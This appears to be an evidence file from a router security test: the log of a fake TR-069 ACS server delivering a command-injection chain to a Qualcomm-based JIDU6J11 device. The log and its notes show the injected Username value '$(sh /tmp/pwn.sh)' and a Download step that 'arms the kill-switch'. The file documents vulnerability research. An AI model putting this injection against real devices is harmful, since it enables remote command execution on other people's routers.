@@ -1,0 +1,60 @@
+# evidence/6j11/01-acs-session-log.txt
+# Verbatim transcript of the PC-hosted fake ACS (2026-12-11, 21:28:00-21:28:16),
+# JIDU6J11 (Qualcomm IPQ9574), factory-default state, PC-hosted delivery
+# (the same serving path as the 6J01 run).
+# Mode: "arm" - lab CA+leaf installed in the device pin bundle,
+# queue = [InformResponse, SetParameterValues(Username=$(sh /tmp/pwn.sh)),
+#          Download, 204 No Content].
+
+[*] ARM mode: serving the lab-CA leaf from bench_acs_arm_cert.pem
+[21:28:00] queue sizes: [538, 722, 781, 106]; spv value: '$(sh /tmp/pwn.sh)'
+[21:28:00] fake ACS (arm) listening on 0.0.0.0:8443
+[21:28:00] CONN from 192.168.31.1:39528 (TLSv1.2)
+[21:28:00] REQUEST 1: POST /ftacs-digest/ACS HTTP/1.1  body=2215B
+[21:28:01] RESPONSE 1: 538B
+[21:28:01] REQUEST 2: POST /ftacs-digest/ACS HTTP/1.1  body=0B
+[21:28:01] RESPONSE 2: 722B
+[21:28:01] REQUEST 3: POST /ftacs-digest/ACS HTTP/1.1  body=531B
+[21:28:01] RESPONSE 3: 781B
+[21:28:01] REQUEST 4: POST /ftacs-digest/ACS HTTP/1.1  body=643B
+[21:28:02] CONN from 192.168.31.1:39526 (TLSv1.2)
+[21:28:02] REQUEST 1: POST /ftacs-digest/ACS HTTP/1.1  body=2215B
+[21:28:02] RESPONSE 4: 106B
+[21:28:02] RESPONSE 1: 538B
+[21:28:02] client closed early
+[21:28:03] client closed - session complete
+[21:28:05] CONN from 192.168.31.1:39602 (TLSv1.2)
+[21:28:05] REQUEST 1: POST /ftacs-digest/ACS HTTP/1.1  body=2215B
+[21:28:06] RESPONSE 1: 538B
+[21:28:06] REQUEST 2: POST /ftacs-digest/ACS HTTP/1.1  body=0B
+[21:28:06] RESPONSE 2: 722B
+[21:28:06] REQUEST 3: POST /ftacs-digest/ACS HTTP/1.1  body=531B
+[21:28:06] RESPONSE 3: 781B
+[21:28:06] REQUEST 4: POST /ftacs-digest/ACS HTTP/1.1  body=643B
+[21:28:07] RESPONSE 4: 106B
+
+# Notes:
+#  - RESPONSE 1 = InformResponse (538B)          -> reply to the bootstrap Inform
+#  - RESPONSE 2 = SetParameterValues (722B)      -> the Username injection value
+#                                                   "$(sh /tmp/pwn.sh)" (16 chars)
+#  - RESPONSE 3 = Download (781B)                -> arms the kill-switch
+#  - RESPONSE 4 = 204 No Content (106B)          -> clean session end
+#  - TLSv1.2, kRSA suites enabled on the listener (findings/02 section 3)
+#  - The interleaved CONN at 21:28:02 is a second agent session racing the
+#    first; both were served to completion.
+#  - The 6J11 agent binds the same request-matched semantics as the 6J01:
+#    one response per client POST, socket held open until the client closes.
+
+# ---- self-signed leg (pristine pinning, armed process; see 04) ----
+[21:28:10] queue sizes: [538, 722, 712, 106]; spv value: '$(sh /tmp/pwn.sh)'
+[21:28:10] fake ACS (exploit) listening on 0.0.0.0:8443
+[21:28:13] CONN from 192.168.31.1:39614 (TLSv1.2)
+[21:28:13] REQUEST 1: POST /ftacs-digest/ACS HTTP/1.1  body=2217B
+[21:28:13] RESPONSE 1: 538B
+[21:28:13] REQUEST 2: POST /ftacs-digest/ACS HTTP/1.1  body=0B
+[21:28:14] RESPONSE 2: 722B
+[21:28:14] REQUEST 3: POST /ftacs-digest/ACS HTTP/1.1  body=531B
+[21:28:14] RESPONSE 3: 712B
+[21:28:14] REQUEST 4: POST /ftacs-digest/ACS HTTP/1.1  body=531B
+[21:28:14] RESPONSE 4: 106B
+[21:28:16] client closed - session complete
